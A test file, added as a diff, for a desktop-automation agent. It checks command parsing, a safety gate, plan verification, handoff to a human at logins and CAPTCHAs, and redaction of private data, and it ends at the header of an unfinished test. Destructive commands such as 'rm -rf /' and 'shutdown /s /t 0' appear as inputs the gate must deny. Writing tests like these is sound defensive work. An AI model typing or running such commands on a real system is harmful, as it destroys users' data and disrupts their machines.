@@ -1,0 +1,801 @@
+namespace skyblood
+
+test "parse commands and formatting" {
+    let c1 = parse_line("click 420 180")?
+    assert c1 is .Some(Cmd.Click { x: 420i64, y: 180i64 })
+
+    let c2 = parse_line("type \"hello world\"")?
+    assert c2 is .Some(Cmd.TypeText { text: "hello world" })
+
+    let c3 = parse_line("press Ctrl+T")?
+    assert c3 is .Some(Cmd.Press { combo: "ctrl+t" })
+
+    let c4 = parse_line("scroll down 4")?
+    assert c4 is .Some(Cmd.Scroll { dir: ScrollDir.Down, amount: 4i64 })
+
+    let c5 = parse_line("- open \"Notepad\"")?
+    assert c5 is .Some(Cmd.OpenApp { name: "Notepad" })
+
+    let c6 = parse_line("drag 200 300 500 600")?
+    assert c6 is .Some(Cmd.Drag { x1: 200i64, y1: 300i64, x2: 500i64, y2: 600i64 })
+    assert format_cmd(Cmd.Drag { x1: 10i64, y1: 20i64, x2: 30i64, y2: 40i64 }) == "drag 10 20 30 40"
+
+    let c7 = parse_line("focus \"Notepad\"")?
+    assert c7 is .Some(Cmd.FocusWindow { title: "Notepad" })
+    let c8 = parse_line("window maximize")?
+    assert c8 is .Some(Cmd.WindowAction { action: "maximize" })
+    assert format_cmd(Cmd.WindowAction { action: "center" }) == "window center"
+
+    let c9 = parse_line("observe \"after resize dialog\"")?
+    assert c9 is .Some(Cmd.Observe { reason: "after resize dialog" })
+    assert format_cmd(Cmd.Observe { reason: "" }) == "observe"
+    assert format_cmd(Cmd.Observe { reason: "menu" }) == "observe \"menu\""
+
+    let c10 = parse_line("click #7")?
+    assert c10 is .Some(Cmd.ClickElement { id: 7i64, button: 0i64, count: 1i64 })
+    assert format_cmd(Cmd.ClickElement { id: 7i64, button: 0i64, count: 1i64 }) == "click #7"
+    assert parse_line("double-click #3")? is .Some(Cmd.ClickElement { id: 3i64, button: 0i64, count: 2i64 })
+    assert parse_line("right-click #2")? is .Some(Cmd.ClickElement { id: 2i64, button: 1i64, count: 1i64 })
+    assert parse_line("paste \"hello Québec\"")? is .Some(Cmd.PasteText { text: "hello Québec" })
+    assert parse_line("clear")? is .Some(Cmd.ClearField)
+
+    assert format_cmd(Cmd.Scroll { dir: ScrollDir.Up, amount: 3i64 }) == "scroll up 3"
+}
+
+test "parse plan ignores fences and captures notes" {
+    let raw = "Sure, here is the plan:\n```\nopen \"Browser\"\npress ctrl+t\ndone \"opened tab\"\n```"
+    let plan = parse_plan(raw)
+    assert plan.cmds.len() == 3u64
+    assert plan.cmds[0u64] is Cmd.OpenApp { name: "Browser" }
+    assert plan.cmds[1u64] is Cmd.Press { combo: "ctrl+t" }
+    assert plan.cmds[2u64] is Cmd.Done { summary: "opened tab" }
+}
+
+test "instant match handles common commands locally" {
+    assert instant_match("scroll down") is .Some(Cmd.Scroll { dir: ScrollDir.Down, amount: 5i64 })
+    assert instant_match("next tab") is .Some(Cmd.Press { combo: "ctrl+tab" })
+    assert instant_match("open Notepad") is .Some(Cmd.OpenApp { name: "Notepad" })
+    assert instant_match("maximize") is .Some(Cmd.WindowAction { action: "maximize" })
+    assert instant_match("snap left") is .Some(Cmd.WindowAction { action: "left" })
+    assert instant_match("focus Chrome") is .Some(Cmd.FocusWindow { title: "Chrome" })
+    assert instant_match("switch to Notepad") is .Some(Cmd.FocusWindow { title: "Notepad" })
+    assert instant_match("go back") is .Some(Cmd.Press { combo: "alt+left" })
+    assert instant_match("save") is .Some(Cmd.Press { combo: "ctrl+s" })
+    assert instant_match("focus Chrome and search youtube") is .None
+    assert instant_match("open notepad and type hello") is .None
+    assert instant_match("open browser then search for blood") is .None
+    assert instant_match("summarize my emails please") is .None
+}
+
+test "safety gate classifies safe, confirm, and deny" {
+    let v_scroll = evaluate_cmd(Cmd.Scroll { dir: ScrollDir.Down, amount: 5i64 })
+    assert v_scroll.risk == Risk.Safe
+
+    let v_enter = evaluate_cmd(Cmd.Press { combo: "enter" })
+    assert v_enter.risk == Risk.Confirm
+
+    let v_del_btn = evaluate_cmd(Cmd.ClickLabel { label: "Delete Account" })
+    assert v_del_btn.risk == Risk.Confirm
+
+    let v_secret = evaluate_cmd(Cmd.TypeText { text: "my password is 123" })
+    assert v_secret.risk == Risk.Confirm
+
+    let v_rm = evaluate_cmd(Cmd.TypeText { text: "rm -rf /" })
+    assert v_rm.risk == Risk.Deny
+
+    let v_cad = evaluate_cmd(Cmd.Press { combo: "ctrl+alt+del" })
+    assert v_cad.risk == Risk.Deny
+
+    let v_ps = evaluate_cmd(Cmd.OpenApp { name: "PowerShell" })
+    assert v_ps.risk == Risk.Confirm
+
+    assert evaluate_cmd(Cmd.PasteText { text: "rm -rf /" }).risk == Risk.Deny
+    assert evaluate_cmd(Cmd.PasteText { text: "my password is secret" }).risk == Risk.Confirm
+    assert evaluate_cmd(Cmd.PasteText { text: "https://example.com" }).risk == Risk.Safe
+    assert evaluate_cmd(Cmd.ClickElement { id: 2i64, button: 0i64, count: 1i64 }).risk == Risk.Safe
+    assert evaluate_cmd(Cmd.ClickElement { id: 2i64, button: 0i64, count: 2i64 }).risk == Risk.Confirm
+    assert evaluate_cmd(Cmd.ClearField).risk == Risk.Safe
+
+    let enter_cmd = Cmd.Press { combo: "enter" }
+    let enter_v = evaluate_cmd(enter_cmd)
+    assert should_prompt_cmd(enter_cmd, enter_v, Mode.Confirm)
+    assert !should_prompt_cmd(enter_cmd, enter_v, Mode.Live)
+    let send_cmd = Cmd.Press { combo: "ctrl+enter" }
+    assert should_prompt_cmd(send_cmd, evaluate_cmd(send_cmd), Mode.Live)
+}
+
+test "claude json result extraction" {
+    let payload = "{\"type\":\"result\",\"is_error\":false,\"result\":\"scroll down 3\\ndone \\\"ok\\\"\"}"
+    let ok_parsed = parse_claude_json(payload)
+    assert !ok_parsed.0
+    assert ok_parsed.1 == "scroll down 3\ndone \"ok\""
+
+    let err_payload = "{\"type\":\"result\",\"is_error\":true,\"result\":\"Your organization does not have access to Claude.\"}"
+    let err_parsed = parse_claude_json(err_payload)
+    assert err_parsed.0
+    assert err_parsed.1 == "Your organization does not have access to Claude."
+
+    let fallback = parse_claude_json("plain fallback")
+    assert !fallback.0
+    assert fallback.1 == "plain fallback"
+}
+
+test "agy stream-json result extraction" {
+    let ok_line = "{\"event\":\"result\",\"result\":{\"status\":\"SUCCESS\",\"response\":\"open notepad\\n\"}}"
+    let parsed_ok = parse_agy_stream_result(ok_line)
+    assert parsed_ok is .Some((true, "open notepad\n"))
+
+    let step_line = "{\"event\":\"step_update\",\"delta\":\"thinking\"}"
+    assert parse_agy_stream_result(step_line) is .None
+
+    let err_line = "{\"event\":\"result\",\"result\":{\"status\":\"ERROR\",\"response\":\"quota exceeded\"}}"
+    let parsed_err = parse_agy_stream_result(err_line)
+    assert parsed_err is .Some((false, "quota exceeded"))
+}
+
+test "backend parsing accepts aliases" {
+    assert parse_backend("codex") is .Some(BackendKind.Codex)
+    assert parse_backend("claude") is .Some(BackendKind.Claude)
+    assert parse_backend("clause") is .Some(BackendKind.Claude)
+    assert parse_backend("agy") is .Some(BackendKind.Agy)
+    assert parse_backend("antigravity") is .Some(BackendKind.Agy)
+    assert parse_backend("demo") is .Some(BackendKind.Demo)
+    assert parse_backend("unknown") is .None
+}
+
+test "executor honors dry-run, deny, and approval" {
+    let d = new_desktop()
+    let deny_v = evaluate_cmd(Cmd.TypeText { text: "rm -rf /" })
+    assert apply_cmd(mut d, Cmd.TypeText { text: "rm -rf /" }, Mode.Live, deny_v, true) == ExecStatus.Denied
+    assert d.actions_blocked == 1u64
+    assert d.actions_run == 0u64
+
+    let safe_v = evaluate_cmd(Cmd.Scroll { dir: ScrollDir.Down, amount: 4i64 })
+    assert apply_cmd(mut d, Cmd.Scroll { dir: ScrollDir.Down, amount: 4i64 }, Mode.DryRun, safe_v, true) == ExecStatus.DryRun
+    assert d.scroll_y == 0i64
+
+    assert apply_cmd(mut d, Cmd.Scroll { dir: ScrollDir.Down, amount: 4i64 }, Mode.Confirm, safe_v, true) == ExecStatus.Executed
+    assert d.scroll_y == 4i64
+}
+
+test "demo brain session runs end-to-end" {
+    let d = new_desktop()
+    let mode = Mode.Confirm
+    let r1_cmd = instant_match("scroll down")
+    assert r1_cmd is .Some(Cmd.Scroll { dir: ScrollDir.Down, amount: 5i64 })
+    match r1_cmd {
+        .Some(c) => {
+            let v = evaluate_cmd(c)
+            assert apply_cmd(mut d, c, mode, v, true) == ExecStatus.Executed
+        },
+        .None => assert false,
+    }
+    assert d.scroll_y == 5i64
+
+    let reply = demo_reply("open browser and search")
+    assert reply.ok
+    let plan = parse_plan(reply.raw_text)
+    assert plan.cmds.len() == 5u64
+    for c in plan.cmds {
+        let v = evaluate_cmd(c)
+        let _ = apply_cmd(mut d, c, mode, v, true)
+    }
+    assert d.active_app == "Browser"
+
+    let bad = demo_reply("rm -rf /")
+    let bad_plan = parse_plan(bad.raw_text)
+    let bad_v = evaluate_cmd(bad_plan.cmds[0u64])
+    assert apply_cmd(mut d, bad_plan.cmds[0u64], Mode.Live, bad_v, true) == ExecStatus.Denied
+    assert d.actions_blocked == 1u64
+}
+
+test "app prefs json round-trip" {
+    let p = AppPrefs {
+        backend: "agy",
+        model: "gemini-4-hydrogen-low",
+        mode: "live",
+        target: "native",
+        mini: true,
+        pinned: true,
+        voice_trigger: 1i64,
+        voice_tts: 2i64,
+        vision_mode: 1i64,
+    }
+    let encoded = std.json.encode(p)
+    let decoded = std.json.decode<AppPrefs>(encoded)?
+    assert decoded.backend == "agy"
+    assert decoded.model == "gemini-4-hydrogen-low"
+    assert decoded.mode == "live"
+    assert decoded.target == "native"
+    assert decoded.mini
+    assert decoded.pinned
+    assert decoded.voice_trigger == 1i64
+    assert decoded.voice_tts == 2i64
+    assert decoded.vision_mode == 1i64
+
+    // Backwards compatibility with older v0.5 prefs JSON missing newer fields
+    let legacy = "{\"backend\":\"agy\",\"model\":\"\",\"mode\":\"live\",\"target\":\"native\"}"
+    let dec_old = std.json.decode<AppPrefs>(legacy)?
+    assert dec_old.mode == "live"
+    assert !dec_old.mini
+    assert dec_old.vision_mode == 0i64
+}
+
+test "verifier catches missing control labels, bad #id, disabled controls, and out-of-bounds drags" {
+    let snap = "Window: \"Untitled - Paint\" rect=(0,0)-(1920,1030) size=1920x1030\nContent: rect=(8,179)-(712,877) size=704x698 center=(360,528)\nControls:\n  #1 [Item] \"Oval\" @ (490,77)\n  #2 [Item] \"Line\" @ (442,77)\n  #3 [Btn] \"Cut\" @ (81,75) [disabled]\n"
+    let good: Vec<Cmd> = Vec.new()
+    good.push(Cmd.ClickElement { id: 1i64, button: 0i64, count: 1i64 })
+    good.push(Cmd.ScrollElement { id: 2i64, dir: ScrollDir.Down, amount: 4i64 })
+    good.push(Cmd.ClickLabel { label: "Oval" })
+    good.push(Cmd.Drag { x1: 200i64, y1: 400i64, x2: 500i64, y2: 650i64 })
+    let ok_rep = verify_plan(good.view_of(), snap)
+    assert ok_rep.issues.is_empty()
+
+    let bad: Vec<Cmd> = Vec.new()
+    bad.push(Cmd.ClickElement { id: 9i64, button: 0i64, count: 1i64 })
+    bad.push(Cmd.ClickElement { id: 3i64, button: 0i64, count: 1i64 })
+    bad.push(Cmd.ScrollElement { id: 12i64, dir: ScrollDir.Down, amount: 3i64 })
+    bad.push(Cmd.ClickLabel { label: "NonExistentTool" })
+    bad.push(Cmd.Drag { x1: 200i64, y1: 400i64, x2: 1200i64, y2: 650i64 })
+    let bad_rep = verify_plan(bad.view_of(), snap)
+    assert bad_rep.issues.len() == 5u64
+
+    let sc = parse_line("scroll #2 down 5")?
+    assert sc is .Some(Cmd.ScrollElement { id: 2i64, dir: ScrollDir.Down, amount: 5i64 })
+}
+
+test "app hint matching filters organically by extracted app key" {
+    assert extract_app_key("Untitled - Paint") == "Paint"
+    assert extract_app_key("Chat — Ren - Google Chrome") == "Google Chrome"
+    assert extract_app_key("Calculatrice") == "Calculatrice"
+    assert extract_app_key("C:\\Users\\inouk\\Downloads") == "File Explorer"
+    assert extract_app_key("D:\\DevTools\\blood\\tmp") == "File Explorer"
+    assert extract_app_key("Resize and Skew") == ""
+    assert extract_app_key("Replace") == ""
+    assert extract_app_key("SkyBlood  —  Blood Computer-Agent Brain") == ""
+
+    let items: Vec<AppHint> = Vec.new()
+    items.push(AppHint { app_match: "Paint", tip: "commit selection before overlapping shapes" })
+    items.push(AppHint { app_match: "Google Chrome", tip: "use ctrl+l for url" })
+    items.push(AppHint { app_match: "File Explorer", tip: "use ctrl+l for address bar" })
+    let store = HintStore { hints: move items }
+
+    let paint_hints = matching_hints_for(store, "Untitled - Paint")
+    assert paint_hints.len() == 1u64
+    assert paint_hints[0u64].contains("commit selection")
+
+    let chrome_hints = matching_hints_for(store, "Chat — Ren - Google Chrome")
+    assert chrome_hints.len() == 1u64
+    assert chrome_hints[0u64].contains("ctrl+l")
+
+    let exp_hints = matching_hints_for(store, "D:\\DevTools\\blood\\tmp")
+    assert exp_hints.len() == 1u64
+    assert exp_hints[0u64].contains("address bar")
+
+    let unknown_hints = matching_hints_for(store, "Totally Unknown App")
+    assert unknown_hints.is_empty()
+}
+
+test "safe pre-open extracts compound app requests and ignores unsafe or simple ones" {
+    let p1 = extract_safe_preopen("open paint and draw a duck")
+    assert p1 is .Some(("paint", "draw a duck"))
+    let p_paren = extract_safe_preopen("open msinfo32 (System Information), maximize it")
+    assert p_paren is .Some(("msinfo32", "maximize it"))
+    let wf = parse_line("window focus \"WordPad\"")?
+    assert wf is .Some(Cmd.FocusWindow { title: "WordPad" })
+
+    let p2 = extract_safe_preopen("switch to Google Chrome then open youtube")
+    assert p2 is .Some(("Google Chrome", "open youtube"))
+
+    let p3 = extract_safe_preopen("focus Notepad, type hello")
+    assert p3 is .Some(("Notepad", "type hello"))
+
+    let p4 = extract_safe_preopen("open notepad, clear, and paste Round 2")
+    assert p4 is .Some(("notepad", "clear, and paste Round 2"))
+
+    assert extract_safe_preopen("open paint") is .None
+    assert extract_safe_preopen("scroll down") is .None
+
+    // Safety check: privileged shell must NOT be Risk.Safe for pre-open bypass.
+    let ps_cmd = Cmd.OpenApp { name: "powershell" }
+    assert evaluate_cmd(ps_cmd).risk == Risk.Confirm
+}
+
+test "recent history formats consecutive context with target window and drag coords" {
+    let steps: Vec<StepResult> = Vec.new()
+    steps.push(StepResult {
+        cmd_text: "drag 250 400 450 550",
+        verdict: Verdict { risk: Risk.Safe, reason: "pointer drag" },
+        status: ExecStatus.Executed,
+    })
+    steps.push(StepResult {
+        cmd_text: "done \"Drew house walls\"",
+        verdict: Verdict { risk: Risk.Safe, reason: "complete turn" },
+        status: ExecStatus.Executed,
+    })
+    let hist: Vec<TurnRecord> = Vec.new()
+    hist.push(TurnRecord {
+        request: "open paint and draw a house",
+        target_window: "Untitled - Paint",
+        backend_used: "agy",
+        instant: false,
+        elapsed_ms: 1200u64,
+        steps: move steps,
+        notes: Vec.new(),
+        error: "",
+    })
+    let summary = format_recent_history(hist.view_of())
+    assert summary.contains("Untitled - Paint")
+    assert summary.contains("drag 250 400 450 550")
+    assert summary.contains("Drew house walls")
+}
+
+test "element ids up to 128 parse and reject out-of-range" {
+    assert parse_line("click #65")? is .Some(Cmd.ClickElement { id: 65i64, button: 0i64, count: 1i64 })
+    assert parse_line("click #84")? is .Some(Cmd.ClickElement { id: 84i64, button: 0i64, count: 1i64 })
+    assert parse_line("click #128")? is .Some(Cmd.ClickElement { id: 128i64, button: 0i64, count: 1i64 })
+    assert parse_line("scroll #72 down 3")? is .Some(Cmd.ScrollElement { id: 72i64, dir: ScrollDir.Down, amount: 3i64 })
+    let bad_zero = try { let _ = parse_line("double-click #0")?; false } catch { _ => true }
+    let bad_over = try { let _ = parse_line("double-click #129")?; false } catch { _ => true }
+    assert bad_zero
+    assert bad_over
+}
+
+test "instant match does not hijack compound press or type requests" {
+    assert instant_match("press ctrl+t") is .Some(Cmd.Press { combo: "ctrl+t" })
+    assert instant_match("type hello world") is .Some(Cmd.TypeText { text: "hello world" })
+    assert instant_match("press ctrl+h and replace foo with bar") is .None
+    assert instant_match("press ctrl+l then type google.com") is .None
+    assert instant_match("type hello and press enter") is .None
+    assert instant_match("type hello, then save") is .None
+}
+
+test "safety gate blocks click #N risky labels (EN and FR) and extended combos/apps" {
+    let snap = "Window: \"Mail\" rect=(0,0)-(1200,800) size=1200x800\nControls:\n  #1 [Btn] \"Reply\" @ (100,80)\n  #2 [Btn] \"Delete\" @ (200,80)\n  #3 [Btn] \"Supprimer définitivement\" @ (300,80)\n  #4 [Btn] \"Envoyer\" @ (400,80)\n"
+    assert resolve_element_label(snap, 1i64) == "reply"
+    assert resolve_element_label(snap, 2i64) == "delete"
+    assert resolve_element_label(snap, 3i64) == "supprimer définitivement"
+    assert resolve_element_label(snap, 99i64) == ""
+
+    let c_safe = Cmd.ClickElement { id: 1i64, button: 0i64, count: 1i64 }
+    let c_del  = Cmd.ClickElement { id: 2i64, button: 0i64, count: 1i64 }
+    let c_fr1  = Cmd.ClickElement { id: 3i64, button: 0i64, count: 1i64 }
+    let c_fr2  = Cmd.ClickElement { id: 4i64, button: 0i64, count: 1i64 }
+    assert evaluate_cmd_with_label(c_safe, resolve_element_label(snap, 1i64)).risk == Risk.Safe
+    assert evaluate_cmd_with_label(c_del, resolve_element_label(snap, 2i64)).risk == Risk.Confirm
+    assert evaluate_cmd_with_label(c_fr1, resolve_element_label(snap, 3i64)).risk == Risk.Confirm
+    assert evaluate_cmd_with_label(c_fr2, resolve_element_label(snap, 4i64)).risk == Risk.Confirm
+
+    assert evaluate_cmd(Cmd.Press { combo: "win+l" }).risk == Risk.Deny
+    assert evaluate_cmd(Cmd.Press { combo: "ctrl+shift+del" }).risk == Risk.Confirm
+    assert evaluate_cmd(Cmd.TypeText { text: "shutdown /s /t 0" }).risk == Risk.Deny
+    assert evaluate_cmd(Cmd.TypeText { text: "mon mot de passe est 1234" }).risk == Risk.Confirm
+    assert evaluate_cmd(Cmd.OpenApp { name: "pwsh" }).risk == Risk.Confirm
+    assert evaluate_cmd(Cmd.OpenApp { name: "wt" }).risk == Risk.Confirm
+    assert evaluate_cmd(Cmd.OpenApp { name: "taskkill" }).risk == Risk.Confirm
+}
+
+test "verifier stops checking stale snapshot after observe or window transition" {
+    let snap = "Window: \"Notepad\" rect=(0,0)-(800,600) size=800x600\nContent: rect=(10,60)-(790,590) size=780x530 center=(400,325)\nControls:\n  #1 [Edit] \"Text Editor\" @ (400,325)\n"
+    let cmds: Vec<Cmd> = Vec.new()
+    cmds.push(Cmd.ClickElement { id: 1i64, button: 0i64, count: 1i64 })
+    cmds.push(Cmd.OpenApp { name: "mspaint" })
+    // After OpenApp, #42 and drag outside Notepad's old rect must NOT be flagged as stale-snapshot errors.
+    cmds.push(Cmd.ClickElement { id: 42i64, button: 0i64, count: 1i64 })
+    cmds.push(Cmd.Drag { x1: 100i64, y1: 200i64, x2: 1400i64, y2: 800i64 })
+    let rep = verify_plan(cmds.view_of(), snap)
+    assert rep.issues.is_empty()
+
+    let cmds2: Vec<Cmd> = Vec.new()
+    cmds2.push(Cmd.Observe { reason: "dialog opened" })
+    cmds2.push(Cmd.ClickLabel { label: "NewDialogButton" })
+    let rep2 = verify_plan(cmds2.view_of(), snap)
+    assert rep2.issues.is_empty()
+}
+
+test "learning privacy excludes sensitive windows and redacts personal/secret data" {
+    // Sensitive windows must NEVER produce an app key for auto-learning
+    assert extract_app_key("Bitwarden Password Manager") == ""
+    assert extract_app_key("1Password") == ""
+    assert extract_app_key("Desjardins AccèsD - Google Chrome") == ""
+    assert extract_app_key("New Tab - Google Chrome (Incognito)") == ""
+    assert extract_app_key("Sign in - Google Accounts") == ""
+    assert extract_app_key("Connexion — Banque Nationale") == ""
+    assert extract_app_key("alice@example.com") == ""
+
+    // Normal apps still extract cleanly
+    assert extract_app_key("Untitled - Paint") == "Paint"
+    assert extract_app_key("D:\\DevTools\\blood\\tmp") == "File Explorer"
+
+    // Hints containing PII, credentials, paths, URLs, or card/token numbers are rejected
+    assert sanitize_learned_hint("Notepad", "Use Ctrl+S to save and Ctrl+F to find.") == "Use Ctrl+S to save and Ctrl+F to find."
+    assert sanitize_learned_hint("Settings", "[Settings] Click search first.") == "Click search first."
+    assert sanitize_learned_hint("Mail", "Email john.doe@company.com before clicking Send.") == ""
+    assert sanitize_learned_hint("Explorer", "Open C:\\Users\\inouk\\Taxes2026.pdf first.") == ""
+    assert sanitize_learned_hint("Chrome", "Visit https://private.bank.com/#t=abcdef1234567890abcdef1234567890") == ""
+    assert sanitize_learned_hint("Form", "Enter card 4532-1122-3344-5566 and CVV.") == ""
+    assert sanitize_learned_hint("App", "Use password mysecret123 to unlock.") == ""
+
+    // Structural failure logs strip quoted user payloads before refinement
+    let stripped = strip_quoted_payloads("- paste \"my email is alice@example.com\"\n- click #3")
+    assert !stripped.contains("alice@example.com")
+    assert stripped.contains("\"<redacted>\"")
+    assert stripped.contains("click #3")
+
+    // Debug log redaction removes sensitive lines while preserving normal lines
+    let logged = redact_for_log("Window: Notepad\nToken: #t=0123456789abcdef0123456789abcdef\nStep: click #1")
+    assert logged.contains("Window: Notepad")
+    assert logged.contains("Step: click #1")
+    assert !logged.contains("0123456789abcdef")
+    assert logged.contains("[redacted sensitive line]")
+}
+
+test "human handoff detects credentials and robot checks and parses ask-human" {
+    let ah = parse_line("ask-human \"Please sign in, then click Resume\"")?
+    assert ah is .Some(Cmd.AskHuman { reason: "Please sign in, then click Resume" })
+    assert format_cmd(Cmd.AskHuman { reason: "Verify human" }) == "ask-human \"Verify human\""
+    assert evaluate_cmd(Cmd.AskHuman { reason: "Verify" }).risk == Risk.Safe
+
+    // Detects password fields, 2FA/sign-in prompts, and CAPTCHA / robot checks (EN & FR)
+    let pw_snap = "Window: \"Portal - Google Chrome\" rect=(0,0)-(1200,800)\nControls:\n#1[Edit]\"Email\"(400,300)\n#2[Password]\"(protected)\"(400,360)\n"
+    assert !detect_human_handoff(pw_snap).is_empty()
+
+    let cap_snap = "Window: \"Just a moment... - Google Chrome\" rect=(0,0)-(1200,800)\nControls:\n#1[Check]\"Verify you are human\"(300,400)\n"
+    assert detect_human_handoff(cap_snap).contains("Robot")
+
+    let fr_cap = "Window: \"Inscription\" rect=(0,0)-(1200,800)\nControls:\n#1[Check]\"Je ne suis pas un robot\"(300,400)\n"
+    assert detect_human_handoff(fr_cap).contains("Robot")
+
+    let otp_snap = "Window: \"Account\" rect=(0,0)-(1200,800)\nControls:\n#1[Edit]\"Verification code\"(300,400)\n"
+    assert !detect_human_handoff(otp_snap).is_empty()
+
+    // Normal apps must NOT false-trigger human handoff
+    let ok_snap = "Window: \"Untitled - Paint\" rect=(0,0)-(1200,800)\nControls:\n#1[Btn]\"Oval\"(490,77)\n"
+    assert detect_human_handoff(ok_snap) == ""
+}
+
+test "path curve parses, verifies bounds, and smart triage classifies demands" {
+    let p = parse_line("path 200 300 250 260 320 280 380 340")?
+    assert p is .Some(Cmd.Path { .. })
+    assert format_cmd(Cmd.Path { pts: [10i64, 20i64, 30i64, 40i64, 50i64, 30i64] }) == "path 10 20 30 40 50 30"
+    assert evaluate_cmd(Cmd.Path { pts: [10i64, 20i64, 30i64, 40i64] }).risk == Risk.Safe
+
+    let snap = "Window: \"Untitled - Paint\" rect=(0,0)-(1920,1030)\nContent: rect=(10,180)-(700,850) size=690x670 center=(355,515)\nControls:\n#1[Btn]\"Pencil\"(200,70)\n"
+    let good: Vec<Cmd> = Vec.new()
+    good.push(Cmd.Path { pts: [100i64, 300i64, 250i64, 250i64, 400i64, 320i64] })
+    assert verify_plan(good.view_of(), snap).issues.is_empty()
+
+    let bad: Vec<Cmd> = Vec.new()
+    bad.push(Cmd.Path { pts: [100i64, 300i64, 900i64, 320i64] })
+    assert verify_plan(bad.view_of(), snap).issues.len() == 1u64
+
+    // Smart Request Triage (0 ms)
+    assert triage_request("open paint and draw a colorful duck on a pond", "") == TaskProfile.VisualCreative
+    assert triage_request("dessine un chat mignon", "") == TaskProfile.VisualCreative
+    assert triage_request("add clouds and shading", "Untitled - Paint") == TaskProfile.VisualCreative
+    assert triage_request("look at the screen and tell me what color it is", "Google Chrome") == TaskProfile.VisualInspect
+    assert triage_request("open notepad and paste hello", "") == TaskProfile.FastStandard
+    assert triage_request("close paint", "Untitled - Paint") == TaskProfile.FastStandard
+}
+
+test "stream text_delta parser and delta UIA snapshot compressor" {
+    let delta_line = "{\"event\":\"step_update\",\"step_update\":{\"step_type\":\"agent_response\",\"text_delta\":\"click #12\\ndrag 10 20 30 40\\n\"}}"
+    assert parse_agy_stream_delta(delta_line) is .Some("click #12\ndrag 10 20 30 40\n")
+    let non_agent = "{\"event\":\"step_update\",\"step_update\":{\"step_type\":\"user_input\",\"text_delta\":\"hi\"}}"
+    assert parse_agy_stream_delta(non_agent) is .None
+    let res_line = "{\"event\":\"result\",\"result\":{\"status\":\"SUCCESS\",\"response\":\"done\"}}"
+    assert parse_agy_stream_delta(res_line) is .None
+
+    let base_snap = "Window: \"Untitled - Paint\" rect=(0,0)-(1920,1030)\nFocused: [Pane] \"Canvas\" @ (360,528)\nContent: rect=(8,179)-(712,877) size=704x698 center=(360,528)\nControls:\n#1[Btn]\"Save\"(49,13)\n#2[Btn]\"Undo\"(75,13)\n#3[Btn]\"Pencil\"(284,85)\n#4[Btn]\"Fill with color\"(313,85)\n#5[SplitBtn]\"Brushes\"(391,85)\n#6[Item]\"Line\"(442,77)\n#7[Item]\"Oval\"(490,77)\n#8[Swatch]\"Black\"(889,75)\n#9[Swatch]\"Yellow\"(1025,75)\n#10[Swatch]\"Turquoise\"(1080,75)\n"
+    // Identical snapshot compresses dramatically
+    let same = compress_ui_snapshot_delta(base_snap, base_snap, "Untitled - Paint", "Untitled - Paint")
+    assert same.contains("UI unchanged")
+    assert same.len() < base_snap.len() / 2u64
+
+    // Single changed focus line compresses while preserving the change and #N reuse notice
+    let moved_focus = base_snap.replace("Focused: [Pane] \"Canvas\" @ (360,528)", "Focused: [Btn] \"Pencil\" @ (284,85)")
+    let diff = compress_ui_snapshot_delta(base_snap, moved_focus, "Untitled - Paint", "Untitled - Paint")
+    assert diff.contains("Focused: [Btn] \"Pencil\"")
+    assert diff.contains("unchanged")
+    assert diff.len() < moved_focus.len()
+
+    // Window change MUST return full snapshot
+    let full = compress_ui_snapshot_delta(base_snap, base_snap, "Notepad", "Untitled - Paint")
+    assert full == base_snap
+}
+
+test "goal sufficiency checker, remember command, and structured App Memory Map" {
+    let rem = parse_line("remember \"Use SplitBtn Brushes, never DropBtn, before freehand path strokes\"")?
+    assert rem is .Some(Cmd.Remember { lesson: "Use SplitBtn Brushes, never DropBtn, before freehand path strokes" })
+    assert format_cmd(Cmd.Remember { lesson: "Commit shapes cleanly" }) == "remember \"Commit shapes cleanly\""
+    assert evaluate_cmd(Cmd.Remember { lesson: "Commit shapes cleanly" }).risk == Risk.Safe
+
+    // 0 ms Goal Sufficiency Gate catches incomplete drawings, missing colors, missing typing, and empty compound turns
+    assert !check_goal_sufficiency("draw a colorful duck on a pond", TaskProfile.VisualCreative, "Untitled - Paint", 3u64, 3u64, 0u64, 1u64, true).is_empty()
+    assert check_goal_sufficiency("draw a colorful duck on a pond", TaskProfile.VisualCreative, "Untitled - Paint", 20u64, 15u64, 0u64, 0u64, true).contains("[Swatch]")
+    assert check_goal_sufficiency("draw a colorful duck on a pond", TaskProfile.VisualCreative, "Untitled - Paint", 25u64, 18u64, 0u64, 4u64, true) == ""
+    assert !check_goal_sufficiency("open notepad and write hello", TaskProfile.FastStandard, "Notepad", 1u64, 1u64, 0u64, 0u64, true).is_empty()
+    assert check_goal_sufficiency("open notepad and write hello", TaskProfile.FastStandard, "Notepad", 2u64, 1u64, 1u64, 0u64, true) == ""
+    assert !check_goal_sufficiency("open calculator and compute 12*12", TaskProfile.FastStandard, "Calculatrice", 0u64, 0u64, 0u64, 0u64, false).is_empty()
+
+    // Structured App Memory Map selective injection (tip+pitfalls always; skills only when requested)
+    let skills: Vec<str> = Vec.new()
+    skills.push("Use closed shapes + Fill with color, then path curves for highlights")
+    let pitfalls: Vec<str> = Vec.new()
+    pitfalls.push("Never click DropBtn Brushes when switching off Fill")
+    let hints: Vec<AppHint> = Vec.new()
+    hints.push(AppHint {
+        app_match: "Paint",
+        tip: "Select tools by #N before dragging.",
+        skills: move skills,
+        pitfalls: move pitfalls,
+        ok_runs: 3u64,
+        fix_runs: 1u64,
+    })
+    let store = HintStore { hints: move hints }
+    let fast_m = matching_hints_for_profile(store, "Untitled - Paint", false)
+    assert fast_m.len() == 2u64
+    let full_m = matching_hints_for_profile(store, "Untitled - Paint", true)
+    assert full_m.len() == 3u64
+    let summary = format_memory_map(store)
+    assert summary.contains("[ok:3 fix:1 · 75%]")
+    assert summary.contains("+ skill:")
+    assert summary.contains("! pitfall:")
+
+    // Struggling app (fix_runs > ok_runs) prioritizes pitfalls first and avoids repeating tip inside skills
+    let hard_skills: Vec<str> = Vec.new()
+    hard_skills.push("Focus first before typing.")
+    hard_skills.push("Use Ctrl+Enter to submit.")
+    let hard_pits: Vec<str> = Vec.new()
+    hard_pits.push("Avoid double-clicking toolbar icons.")
+    let hard_list: Vec<AppHint> = Vec.new()
+    hard_list.push(AppHint {
+        app_match: "TestApp",
+        tip: "Focus first before typing.",
+        skills: move hard_skills,
+        pitfalls: move hard_pits,
+        ok_runs: 1u64,
+        fix_runs: 4u64,
+    })
+    let matched = matching_hints_for_profile(HintStore { hints: move hard_list }, "MyDoc - TestApp", true)
+    assert matched[0u64].starts_with("CRITICAL Avoid:")
+    assert matched.len() == 3u64
+}
+
+test "natural EN and FR instant commands match locally without hijacking compound requests" {
